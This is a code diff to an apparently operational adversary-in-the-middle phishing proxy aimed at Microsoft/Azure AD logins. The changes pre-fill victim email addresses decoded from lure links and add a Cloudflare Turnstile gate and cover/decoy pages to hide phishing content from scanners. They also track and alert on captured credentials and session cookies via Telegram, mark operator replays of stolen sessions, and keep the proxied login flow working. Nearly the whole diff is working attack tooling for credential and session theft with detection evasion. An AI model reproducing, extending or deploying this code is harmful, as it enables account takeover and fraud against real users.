@@ -18,7 +18,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, rewriteHtml, fixRscFlightHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl, unmapHostsInText } = require('./rewrite');
+const { streamHtml, rewriteHtml, fixRscFlightHtml, fixFlightRows, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl, unmapHostsInText } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -34,6 +34,17 @@ const DEFAULT_USER_AGENT =
 // almost every hop, so the browser's Cookie header (inbound) and upstream's
 // Set-Cookie pile (outbound) both outgrow the default. 128 KB.
 const HEADER_LIMIT = 131072;
+
+// Turnstile interstitial state. `_ID` scopes a pass to one browser, `_TS` holds
+// the signed pass itself. Both are host-agnostic (Path=/) because the gate also
+// serves sibling phish hosts.
+const TS_COOKIE = '__sable_ts';
+const TS_COOKIE_ID = '__sable_tid';
+
+function ownCookie(req, name) {
+  const hit = parseCookieHeader((req.headers && req.headers.cookie) || '').find((c) => c.name === name);
+  return hit ? hit.value : '';
+}
 
 // Resolve an upstream host by real DNS, NOT the OS resolver.
 //
@@ -195,6 +206,60 @@ function isRootLandingRequest(url) {
   return /[?&]l=/.test(q);
 }
 
+// ---------------------------------------------------------------- prefill
+
+// The address a campaign wants pre-filled can arrive on the lure link. The
+// names are ours, not upstream's, so they are lost when the landing replaces
+// the request path - read them once, keep them on the session, and re-attach as
+// `login_hint` when the landing is built.
+const PREFILL_PARAMS = ['login_hint', 'email', 'eml', 'upn'];
+const EMAIL_RE = /^[^@\s]+@[^@\s]+\.[^@\s]+$/;
+
+// Accepts a plain address, URL-encoded base64, or the reversed-base64 form the
+// O365 gate kits use, because senders paste whichever their platform produces.
+function decodePrefill(value) {
+  let s = String(value || '').trim();
+  if (!s) return null;
+  try { s = decodeURIComponent(s); } catch (err) { /* keep raw */ }
+  if (EMAIL_RE.test(s)) return s;
+  const unb64 = (t) => {
+    const clean = t.replace(/-/g, '+').replace(/_/g, '/').replace(/=+$/, '');
+    try {
+      const d = Buffer.from(clean, 'base64').toString('utf8').trim();
+      return EMAIL_RE.test(d) ? d : '';
+    } catch (err) {
+      return '';
+    }
+  };
+  const direct = unb64(s);
+  if (direct) return direct;
+  const reversed = s.split('').reverse().join('').replace(/^=+/, '');
+  return unb64(reversed) || null;
+}
+
+function readPrefill(url) {
+  let params;
+  try { params = new URL(url || '/', 'https://x').searchParams; } catch (err) { return null; }
+  for (const name of PREFILL_PARAMS) {
+    const value = params.get(name);
+    if (!value) continue;
+    const email = decodePrefill(value);
+    if (email) return email;
+  }
+  return null;
+}
+
+// Merge a `login_hint` into a landing path without disturbing its own query
+// (client_id, PKCE challenge, redirect_uri). An existing hint wins.
+function withPrefill(path, email) {
+  if (!email) return path;
+  const [base, query = ''] = String(path).split('?');
+  const params = new URLSearchParams(query);
+  if (!params.get('login_hint')) params.set('login_hint', email);
+  const out = params.toString();
+  return out ? `${base}?${out}` : base;
+}
+
 // Pick the right decoder for an upstream Content-Encoding, or null when the
 // body is already identity. `br` needs Node's brotli; all three are built in.
 function decoderFor(encoding) {
@@ -210,6 +275,15 @@ function decoderFor(encoding) {
 function resolveUpstream(phishlet, phishHost, pathWithQuery) {
   const base = phishlet.baseDomain;
 
+  // A drift host the rewriter mapped earlier resolves back to the exact host it
+  // came from. Without this, the phish host has lost the parent domain and the
+  // apex entry below would glue the label onto the apex origin.
+  const driftMap = phishlet.hostMap && phishlet.hostMap.drift;
+  if (driftMap) {
+    const learned = driftMap.get(phishHost);
+    if (learned) return { origHost: learned, scheme: 'https', landing: null, entry: null, drifted: true };
+  }
+
   // Longest phish-suffix wins, and any extra leading label is carried onto the
   // upstream host - the exact inverse of mapHost's suffix rule. Without this,
   // `copilot.cloud.<base>` matched the `cloud.<base>` entry and was sent to
@@ -218,6 +292,11 @@ function resolveUpstream(phishlet, phishHost, pathWithQuery) {
   let best = null;
   for (const h of phishlet.hosts) {
     const phish = h.phish_sub ? `${h.phish_sub}.${base}` : base;
+    // The bare-apex entry is a suffix of every name under the base. If it took
+    // drift hosts too, every undeclared label would be glued onto the apex
+    // origin (`<label>.www.microsoft.com` - currently all NXDOMAIN). Keep it
+    // for the apex itself; drift falls through to the label/first-host routes.
+    if (!h.phish_sub && phishHost !== base) continue;
     if (phishHost === phish || phishHost.endsWith(`.${phish}`)) {
       if (!best || phish.length > best.phish.length) best = { h, phish };
     }
@@ -276,6 +355,9 @@ class ProxyServer {
     this.jars = options.jars || new JarStore();
     // ip|ua -> { id, at } for collapsing the parallel first-hit race (see sessionFrom).
     this.recentByClient = new Map();
+    // child session id -> parent session id, captured at mint time so the row can
+    // record its capture (silent-auth rows chain to the login they continue).
+    this.sessionParent = new Map();
     this.sessionCookie = options.sessionCookie || '__sable_sid';
     // sessionId -> first-seen ms, so a burn can tell an in-flight login (seen
     // before the burn) from a brand-new visitor (seen after) it must decoy.
@@ -293,6 +375,13 @@ class ProxyServer {
       Number(process.env.SABLE_LIVE_PERSIST_MS || process.env.AITM_LIVE_PERSIST_MS) || 90 * 86400e3;
     // Sessions created by a replay during a burn, exempt from the burn decoy.
     this.burnExempt = new Set();
+    // Sessions a replay ("open live") bound to — their own operator row, and
+    // not the victim row they were minted from. Marked so the Telegram alert can
+    // tell an operator replay/refresh apart from a real victim.
+    this.replaySessions = new Set();
+    // sessionId -> pre-filled address carried on the lure link. Bounded: only a
+    // root landing reads it, and it is dropped with the session's own lifetime.
+    this.prefill = new Map();
     this.cloak = options.cloak || new Cloak({
       log: (t, d) => this.log(t, d)
     });
@@ -466,6 +555,9 @@ class ProxyServer {
       secure,
       ua: req.headers['user-agent'] || '',
       referer: req.headers.referer || '',
+      // A keepalive walk is server-side: it must not make a capture look freshly
+      // touched. `seen` in the dashboard reads last_activity, not last_seen.
+      keepalive: String(req.headers['x-sable-keepalive'] || '') === '1',
       status: 0,
       upstream: null,
       bytes: 0,
@@ -473,6 +565,7 @@ class ProxyServer {
     };
 
     const finish = () => {
+      if (record.keepalive) record.note = 'keepalive';
       record.ms = Date.now() - started;
       this.onResponse(record);
       this.log('request', record);
@@ -611,12 +704,13 @@ class ProxyServer {
         record.phishlet = 'aad';
         return handleAad(req, res);
       }
-      return this.fallbackPage(res, record, host);
+      return this.fallbackPage(req, res, record, host, url);
     }
 
     // Cover form submit (button on the cover page). Verifies Turnstile when
     // configured, then drops the visitor into the real flow with the cover lure.
     if (url.split('?')[0] === '/.sable/cover') return this.handleCoverForm(req, res, host, url);
+    if (url.split('?')[0] === '/.sable/ts') return this.handleGateForm(req, res, host, url);
 
     // MSAL's discovery reaches us at our own authority host too (the injected
     // shim rewrites it there when the victim resolves login.microsoftonline.com
@@ -656,6 +750,10 @@ class ProxyServer {
     // phishlet's session row (which is labelled with its first phishlet/host).
     const sessionId = this.sessionFrom(req, res, host, phishlet, { newLogin: isRootLandingRequest(url) });
     record.sessionId = sessionId;
+    // A replay hop (the injector's reset bridge, or a `__keep` target load) means
+    // this is an operator replay, not a victim: mark the session so the alert
+    // stays quiet for it (and for its later refreshes).
+    if (isReplayHop(url)) this.markReplaySession(sessionId);
 
     // Remember when this session was first seen. A burn decoys sessions first
     // seen at/after the burn, so a login already mid-flight keeps going.
@@ -669,6 +767,15 @@ class ProxyServer {
     }
     record.phishlet = phishlet.name;
     const jar = this.jars.get(sessionId);
+
+    // A pre-filled address on the link is stored per session: the landing
+    // replacement below drops query params, and later reloads drop the whole
+    // URL, so the session is the only place it survives.
+    const arrived = readPrefill(url);
+    if (arrived && sessionId) {
+      this.prefill.set(sessionId, arrived);
+      if (this.prefill.size > 5000) this.prefill.delete(this.prefill.keys().next().value);
+    }
 
     // Anti-bot gates run before anything is proxied, so a scanner never
     // touches the IdP and never appears as a session.
@@ -742,7 +849,7 @@ class ProxyServer {
     if (isReplayHop(url) && sessionId) this.burnExempt.add(sessionId);
     if (this.isBurnDecoy(req, sessionId) && !isReplayHop(url)) {
       record.cloak = { decision: 'decoy', gate: 'burn', reason: 'burn: new visitor decoyed' };
-      return this.fallbackPage(res, record, host);
+      return this.fallbackPage(req, res, record, host, url, sessionId, cookies);
     }
 
     const verdict = this.cloak.evaluate({
@@ -783,7 +890,7 @@ class ProxyServer {
     if (verdict.decision === 'decoy') {
       record.status = 404;
       record.note = `decoy(${verdict.gate || '?'}): ${verdict.reason || ''}`;
-      return this.fallbackPage(res, record, host);
+      return this.fallbackPage(req, res, record, host, url, sessionId, cookies);
     }
     if (verdict.delayMs) {
       // Delay is applied after the cheap gates so it only costs real visitors.
@@ -928,7 +1035,9 @@ class ProxyServer {
         at: now,
         ip: record.ip || '',
         ua: record.ua || '',
-        referer: record.referer || ''
+        referer: record.referer || '',
+        parentId: this.sessionParent.get(sessionId),
+        activity: !record.keepalive
       });
       for (const hit of fresh) {
         this.db.addCapture({
@@ -951,6 +1060,7 @@ class ProxyServer {
       sessionId,
       phishlet: phishlet.name,
       at: now,
+      keepalive: !!record.keepalive,
       hits: fresh,
       cookies: runCookieCapture(phishlet, this.jars.get(sessionId)),
       url: record.url,
@@ -981,7 +1091,9 @@ class ProxyServer {
         at: record.at,
         ip: this.clientIp(req),
         ua: record.ua,
-        referer: record.referer
+        referer: record.referer,
+        parentId: this.sessionParent.get(sessionId),
+        activity: !record.keepalive
       });
     }
 
@@ -1024,6 +1136,12 @@ class ProxyServer {
     // intended app.
     const onlyPath = isRootLandingRequest(url);
     if (onlyPath && route.landing) targetPath = route.landing;
+    // Pre-fill only on the landing itself; a later in-flow request must keep the
+    // URL AAD handed back or the challenge/consent legs break.
+    if (onlyPath && sessionId) {
+      const email = this.prefill.get(sessionId);
+      if (email) targetPath = withPrefill(targetPath, email);
+    }
 
     // A live-replay hop carries `?__keep=<names>` (see export.js): the cookie names
     // the planted jar defines. The relay expires every OTHER cookie the browser
@@ -1139,9 +1257,17 @@ class ProxyServer {
     // cookies - so a replay opens the WRONG mailbox ("log in as B, replay lands
     // in A"). Only rotate when the old session actually completed a login, so
     // the fluent page's own root reloads mid-flow don't split one session.
+    let parent = null;
     if (existing && existing.value && /^[A-Za-z0-9_-]{16,64}$/.test(existing.value)) {
-      const rotate = opts.newLogin && this.sessionCompletedLogin(existing.value);
+      // A keepalive walk is not a new victim login: rotating on it minted a new
+      // session per refresh (one row every sweep) and left the real jar untouched.
+      const keepalive = String(req.headers['x-sable-keepalive'] || '') === '1';
+      const rotate = opts.newLogin && !keepalive && this.sessionCompletedLogin(existing.value);
       if (!rotate) return existing.value;
+      // A rotated login continues this client's capture: record the parent. It is
+      // detached again the moment this row captures its own credentials, so two
+      // victims on one client each end up with their own capture.
+      parent = existing.value;
     }
 
     // First hit(s) of a visit arrive in parallel across phish hosts, all before
@@ -1153,20 +1279,54 @@ class ProxyServer {
     // two phishlets hit by the same client do not collapse into one session.
     const clientKey = `${this.clientIp(req)}|${req.headers['user-agent'] || ''}|${name}`;
     const recent = this.recentByClient.get(clientKey);
-    if (recent && Date.now() - recent.at < 120000) {
+    // A root landing is a new visit and may be a new victim: reuse only the tight
+    // anti-race window. Every OTHER request (silent-auth POSTs, token refreshes,
+    // subresources) belongs to the client's current capture even after minutes, so
+    // it must not mint a row of its own - that produced a "just now" row every few
+    // minutes from an open app tab.
+    const reuseMs = opts.newLogin ? 120000 : 12 * 3600 * 1000;
+    if (recent && Date.now() - recent.at < reuseMs) {
       this.attachSessionCookie(res, host, recent.id, phishlet);
       recent.at = Date.now();
       return recent.id;
     }
+    // The in-memory map is empty after a restart: adopt the client's last session
+    // from the DB instead of minting a row for a routine token refresh.
+    if (!recent && !opts.newLogin && this.db && this.db.sessionForClient) {
+      try {
+        const row = this.db.sessionForClient(this.clientIp(req), req.headers['user-agent'] || '', phishlet.name, Date.now() - reuseMs);
+        if (row) {
+          this.attachSessionCookie(res, host, row.id, phishlet);
+          this.recentByClient.set(clientKey, { id: row.id, at: Date.now() });
+          return row.id;
+        }
+      } catch (err) { /* fall through to mint */ }
+    }
+
+    // No live sibling: this new row is a continuation of whatever this client had
+    // (a second tab/refresh without the cookie). Its own creds will promote it.
+    if (!parent && recent && recent.id) parent = recent.id;
 
     const id = crypto.randomBytes(18).toString('base64url');
+    if (parent) this.sessionParent.set(id, parent);
     this.attachSessionCookie(res, host, id, phishlet);
     this.recentByClient.set(clientKey, { id, at: Date.now() });
     if (this.recentByClient.size > 500) {
-      const cut = Date.now() - 300000;
+      const cut = Date.now() - 12 * 3600 * 1000;
       for (const [k, v] of this.recentByClient) if (v.at < cut) this.recentByClient.delete(k);
     }
+    if (this.sessionParent.size > 5000) this.sessionParent.clear();
     return id;
+  }
+
+  // Flag a session as operator-replay-originated. Persisted in `meta` so a
+  // restart keeps it silent too. Idempotent.
+  markReplaySession(id) {
+    if (!id) return;
+    if (this.replaySessions.has(id)) return;
+    this.replaySessions.add(id);
+    console.log('[replaymark] session ' + String(id).slice(0, 8));
+    if (this.db && this.db.setMeta) { try { this.db.setMeta('replay:' + id, 1); } catch (err) { /* alert only */ } }
   }
 
   attachSessionCookie(res, host, id, phishletArg) {
@@ -1313,15 +1473,93 @@ class ProxyServer {
     req.pipe(up);
   }
 
-  // Fallback page for a non-passing request: the cover site when enabled (a
-  // real 200 page — scanners index something plausible), else the 404 decoy.
-  fallbackPage(res, record, host) {
+  // Fallback page for a non-passing request, in priority order:
+  //   1. the Turnstile interstitial, when 'gate' mode is configured — a visitor
+  //      is cleared by Cloudflare before any branded copy exists to match on;
+  //   2. an external, real-site bounce for a bare host with no lure (someone
+  //      typed the domain, or a scanner stripped the query);
+  //   3. the cover (a real 200 page scanners index), else the 404 decoy.
+  fallbackPage(req, res, record, host, url, sessionId, cookies) {
+    const ts = this.cloak.turnstile();
+    const passCookie = cookies && cookies[TS_COOKIE];
+    const tid = (cookies && cookies[TS_COOKIE_ID]) || '';
+    if (this.cloak.gateMode() && !this.cloak.gatePassed(tid, passCookie)) {
+      record.status = 200;
+      record.note = 'turnstile gate';
+      return this.sendGate(req, res, host, url || '/');
+    }
+
+    let params = null;
+    try { params = new URL(url || '/', 'https://x').searchParams; } catch (err) { /* no query */ }
+    const lured = Boolean(params && params.get('l'));
+    const bare = this.cloak.bareRedirect();
+    if (bare && !this.cloak.gateMode() && !lured && isRootLandingRequest(url || '/')) {
+      record.status = 302;
+      record.note = 'bare host -> external';
+      res.writeHead(302, { location: bare, 'cache-control': 'no-store', 'content-length': 0 });
+      return res.end();
+    }
+
     if (this.cloak.coverConfig().enabled !== false) {
       record.status = 200;
       return this.sendCover(res, host);
     }
     record.status = 404;
     return this.sendDecoy(res, 404, 'Page not found', host);
+  }
+
+  // Serve the Turnstile interstitial, minting the short-lived id the pass
+  // cookie is signed against. The id rides in a cookie AND the form, so a pass
+  // cannot be replayed onto another visitor.
+  sendGate(req, res, host, returnTo) {
+    const existing = ownCookie(req, TS_COOKIE_ID);
+    const tid = existing || crypto.randomBytes(9).toString('hex');
+    const body = this.cloak.gatePage({ returnTo: returnTo || '/', tid });
+    // Domain-scoped like the challenge cookies: the pass must survive the hop to
+    // a sibling phish host (aadcdn./accounts.), or the gate re-asks every page.
+    const dom = this.cloak.baseDomain ? `; Domain=${this.cloak.baseDomain}` : '';
+    const setCookie = [`${TS_COOKIE_ID}=${tid}; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=21600${dom}`];
+    res.writeHead(200, {
+      'content-type': 'text/html; charset=utf-8',
+      'content-length': Buffer.byteLength(body),
+      'cache-control': 'no-store',
+      'set-cookie': setCookie,
+      'x-content-type-options': 'nosniff'
+    });
+    res.end(body);
+  }
+
+  // Gate submit -> siteverify -> signed pass cookie -> back to the original URL.
+  handleGateForm(req, res, host, url) {
+    const q = new URL(url, 'https://x');
+    const ts = this.cloak.turnstile();
+    const dom = this.cloak.baseDomain ? `; Domain=${this.cloak.baseDomain}` : '';
+    const chunks = [];
+    req.on('data', (c) => chunks.push(c));
+    req.on('end', async () => {
+      const form = new URLSearchParams(Buffer.concat(chunks).toString());
+      const rt = form.get('rt') || '/';
+      const tid = form.get('tid') || ownCookie(req, TS_COOKIE_ID) || '';
+      const token = form.get('cf-turnstile-response');
+      const ok = ts.secret && await this.verifyTurnstile(ts.secret, token, this.clientIp(req));
+      if (!ok || !tid) {
+        const body = this.cloak.gatePage({ returnTo: rt, tid, error: 'Verification failed. Try the check again.' });
+        res.writeHead(403, {
+          'content-type': 'text/html; charset=utf-8',
+          'content-length': Buffer.byteLength(body),
+          'cache-control': 'no-store',
+          'set-cookie': `${TS_COOKIE_ID}=${tid}; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=21600${dom}`
+        });
+        return res.end(body);
+      }
+      res.writeHead(302, {
+        location: rt,
+        'set-cookie': `${TS_COOKIE}=${this.cloak.issueGatePass(tid)}; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=21600${dom}`,
+        'cache-control': 'no-store',
+        'content-length': 0
+      });
+      res.end();
+    });
   }
 
   sendCover(res, host) {
@@ -1348,7 +1586,7 @@ class ProxyServer {
       });
       res.end();
     };
-    if (!ts.secret) return go();
+    if (!ts.secret || this.cloak.gateMode()) return go();
     const chunks = [];
     req.on('data', (c) => chunks.push(c));
     req.on('end', async () => {
@@ -1478,6 +1716,15 @@ class ProxyServer {
     // We re-stream the body, so framing headers from the client are stale.
     if (bodyLength !== undefined) out['content-length'] = String(bodyLength);
     if (!out['accept-language']) out['accept-language'] = 'en-US,en;q=0.9';
+    if (req.url && (req.url.indexOf('challenge') !== -1 || req.url.indexOf('validate') !== -1)) {
+      try {
+        process.stderr.write('DBGUP ' + String(req.method) + ' ' + String(req.url).slice(0, 70) +
+          ' | cookie=' + String(out.cookie || '') +
+          ' | origin=' + String(out.origin || '') +
+          ' | referer=' + String(out.referer || '') +
+          ' | ua=' + String(out['user-agent'] || '').slice(0, 40) + '\n');
+      } catch (e) { /* debug only */ }
+    }
     return out;
   }
 
@@ -1529,7 +1776,9 @@ class ProxyServer {
     // Snapshot on ANY auth step, whether or not the values were fresh. Gating
     // this on fresh hits meant a beaconed login captured no cookies at all.
     if (credentialHits.length > 0 || isAuthRequest(phishlet, req)) {
-      this.snapshotSession(sessionId, phishlet, credentialHits.length ? 'credential' : 'auth', {
+      // Keepalive verbs still look like auth steps; keep them out of the capture date.
+      const reason = record && record.keepalive ? 'keepalive' : (credentialHits.length ? 'credential' : 'auth');
+      this.snapshotSession(sessionId, phishlet, reason, {
         allowEmpty: credentialHits.length > 0
       });
     }
@@ -1585,6 +1834,21 @@ class ProxyServer {
     if (row && row.creds_count > 0 && row.status !== 'captured') {
       this.db.markCaptured(sessionId, now);
     }
+
+    // The snapshot is where a real cookie capture lands: the request/beacon
+    // paths only carry body hits (and drop `kind: cookie` rules outright), so
+    // without an event here the Telegram cookie alert and the live "captured"
+    // toast never fired for the cookies that actually make a session ready.
+    this.onCapture({
+      sessionId,
+      phishlet: phishlet.name,
+      at: now,
+      reason,
+      hits: cookies.map((c) => ({ kind: 'cookie', name: c.name, value: c.value, source: 'cookie' })),
+      cookies,
+      url: '',
+      method: 'cookie'
+    });
     return true;
   }
 
@@ -1831,7 +2095,8 @@ class ProxyServer {
         baseDomain: phishlet.baseDomain,
         phishHost: host,
         origHost,
-        origDomains: phishlet.domains || []
+        origDomains: phishlet.domains || [],
+        hostCookieScope: phishlet.hostCookieScope
       })).filter(Boolean);
       headers['set-cookie'] = stored.length ? stored.map((c) => {
         // Microsoft re-sets its session cookies without an expiry, so the browser
@@ -1847,7 +2112,9 @@ class ProxyServer {
       const status = upRes.statusCode;
       if (stored.length && (status < 400)) {
         try {
-          this.snapshotSession(ctx.sessionId, phishlet, 'response-cookies');
+          // A keepalive walk writes its own reason: the cookies are renewed but the
+          // capture did not happen now, so the UI must not date the capture to it.
+          this.snapshotSession(ctx.sessionId, phishlet, record.keepalive ? 'keepalive' : 'response-cookies');
         } catch (err) {
           this.log('capture:snapshot-error', { message: err.message });
         }
@@ -2008,7 +2275,15 @@ class ProxyServer {
       body.on('end', () => {
         const text = Buffer.concat(chunks).toString('utf8');
         this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
-        const rewritten = phishlet.rewriteText(text);
+        // React flight / RSC soft-nav (`text/x-component`) is row-structured:
+        // `<id>:<tag><hexlen>,<content>`. A blind whole-body host rewrite grows
+        // the content but leaves the hex prefix behind, the client's flight
+        // reader consumes the stale length, the stream desyncs and it throws
+        // React #412 ("Something went wrong"). Parse rows and recompute the
+        // length the way `fixRscFlightHtml` does for the inline HTML copy.
+        const rewritten = contentType.includes('x-component')
+          ? fixFlightRows(text, phishlet.rewriteText)
+          : phishlet.rewriteText(text);
         record.bytes = Buffer.byteLength(rewritten);
         res.end(Buffer.from(rewritten, 'utf8'));
       });
@@ -2105,6 +2380,10 @@ function compilePhishlet(doc, options = {}) {
     capture: doc.capture || [],
     cloak: doc.cloak || {},
     liveTarget: doc.live_target || '',
+    // Opt-in: keep a cookie Domain that names the origin host on the matching
+    // phish host instead of collapsing it onto the apex. Defaults off so
+    // Microsoft's scope is byte-identical to before (D-something).
+    hostCookieScope: !!doc.host_cookie_scope,
     rewriteText: replaceHosts
   };
 }
@@ -2117,6 +2396,9 @@ module.exports = {
   parseCookies,
   isNavigationRequest,
   isRootLandingRequest,
+  decodePrefill,
+  readPrefill,
+  withPrefill,
   foldAuthorityTenant,
   DEFAULT_USER_AGENT,
   addSelfToCsp,
